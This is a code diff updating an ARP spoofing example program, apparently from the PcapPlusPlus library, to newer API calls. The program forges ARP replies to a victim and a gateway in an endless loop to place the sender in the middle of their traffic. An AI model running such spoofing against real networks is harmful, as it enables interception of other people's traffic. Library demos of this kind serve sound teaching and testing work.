@@ -1,13 +1,14 @@
 #include <iostream>
 #include <fstream>
-#include <MacAddress.h>
-#include <IpAddress.h>
-#include <PcapPlusPlusVersion.h>
-#include <SystemUtils.h>
-#include <PcapLiveDeviceList.h>
-#include <PcapLiveDevice.h>
-#include <EthLayer.h>
-#include <ArpLayer.h>
+#include "MacAddress.h"
+#include "IpAddress.h"
+#include "PcapPlusPlusVersion.h"
+#include "SystemUtils.h"
+#include "PcapLiveDeviceList.h"
+#include "PcapLiveDevice.h"
+#include "Packet.h"
+#include "EthLayer.h"
+#include "ArpLayer.h"
 #include <getopt.h>
 
 #define EXIT_WITH_ERROR(reason)                                                                                        \
@@ -66,8 +67,7 @@ pcpp::MacAddress getMacAddress(const pcpp::IPv4Address& ipAddr, pcpp::PcapLiveDe
 	pcpp::MacAddress macSrc = pDevice->getMacAddress();
 	pcpp::MacAddress macDst(0xff, 0xff, 0xff, 0xff, 0xff, 0xff);
 	pcpp::EthLayer ethLayer(macSrc, macDst, static_cast<uint16_t>(PCPP_ETHERTYPE_ARP));
-	pcpp::ArpLayer arpLayer(pcpp::ARP_REQUEST, pDevice->getMacAddress(), pDevice->getMacAddress(),
-	                        pDevice->getIPv4Address(), ipAddr);
+	pcpp::ArpLayer arpLayer(pcpp::ArpRequest(pDevice->getMacAddress(), pDevice->getIPv4Address(), ipAddr));
 
 	arpRequest.addLayer(&ethLayer);
 	arpRequest.addLayer(&arpLayer);
@@ -82,10 +82,10 @@ pcpp::MacAddress getMacAddress(const pcpp::IPv4Address& ipAddr, pcpp::PcapLiveDe
 	}
 
 	// send the arp request and wait for arp reply
-	pDevice->sendPacket(&arpRequest);
+	pDevice->sendPacket(arpRequest);
 	pcpp::RawPacketVector capturedPackets;
 	pDevice->startCapture(capturedPackets);
-	pcpp::multiPlatformSleep(2);
+	std::this_thread::sleep_for(std::chrono::seconds(2));
 	pDevice->stopCapture();
 
 	if (capturedPackets.size() < 1)
@@ -137,7 +137,7 @@ void doArpSpoofing(pcpp::PcapLiveDevice* pDevice, const pcpp::IPv4Address& gatew
 	// Create ARP reply for the gateway
 	pcpp::Packet gwArpReply(500);
 	pcpp::EthLayer gwEthLayer(deviceMacAddress, gatewayMacAddr, static_cast<uint16_t>(PCPP_ETHERTYPE_ARP));
-	pcpp::ArpLayer gwArpLayer(pcpp::ARP_REPLY, pDevice->getMacAddress(), gatewayMacAddr, victimAddr, gatewayAddr);
+	pcpp::ArpLayer gwArpLayer(pcpp::ArpReply(pDevice->getMacAddress(), victimAddr, gatewayMacAddr, gatewayAddr));
 	gwArpReply.addLayer(&gwEthLayer);
 	gwArpReply.addLayer(&gwArpLayer);
 	gwArpReply.computeCalculateFields();
@@ -145,7 +145,7 @@ void doArpSpoofing(pcpp::PcapLiveDevice* pDevice, const pcpp::IPv4Address& gatew
 	// Create ARP reply for the victim
 	pcpp::Packet victimArpReply(500);
 	pcpp::EthLayer victimEthLayer(deviceMacAddress, victimMacAddr, static_cast<uint16_t>(PCPP_ETHERTYPE_ARP));
-	pcpp::ArpLayer victimArpLayer(pcpp::ARP_REPLY, pDevice->getMacAddress(), victimMacAddr, gatewayAddr, victimAddr);
+	pcpp::ArpLayer victimArpLayer(pcpp::ArpReply(pDevice->getMacAddress(), gatewayAddr, victimMacAddr, victimAddr));
 	victimArpReply.addLayer(&victimEthLayer);
 	victimArpReply.addLayer(&victimArpLayer);
 	victimArpReply.computeCalculateFields();
@@ -154,13 +154,13 @@ void doArpSpoofing(pcpp::PcapLiveDevice* pDevice, const pcpp::IPv4Address& gatew
 	std::cout << "Sending ARP replies to victim and to gateway every 5 seconds..." << std::endl << std::endl;
 	while (1)
 	{
-		pDevice->sendPacket(&gwArpReply);
+		pDevice->sendPacket(gwArpReply);
 		std::cout << "Sent ARP reply: " << gatewayAddr << " [gateway] is at MAC address " << deviceMacAddress << " [me]"
 		          << std::endl;
-		pDevice->sendPacket(&victimArpReply);
+		pDevice->sendPacket(victimArpReply);
 		std::cout << "Sent ARP reply: " << victimAddr << " [victim] is at MAC address " << deviceMacAddress << " [me]"
 		          << std::endl;
-		pcpp::multiPlatformSleep(5);
+		std::this_thread::sleep_for(std::chrono::seconds(5));
 	}
 }
 
@@ -237,7 +237,7 @@ int main(int argc, char* argv[])
 		EXIT_WITH_ERROR("Gateway address is not valid");
 	}
 
-	pcpp::PcapLiveDevice* pIfaceDevice = pcpp::PcapLiveDeviceList::getInstance().getPcapLiveDeviceByIp(ifaceAddr);
+	pcpp::PcapLiveDevice* pIfaceDevice = pcpp::PcapLiveDeviceList::getInstance().getDeviceByIp(ifaceAddr);
 
 	// Verifying interface is valid
 	if (pIfaceDevice == nullptr)
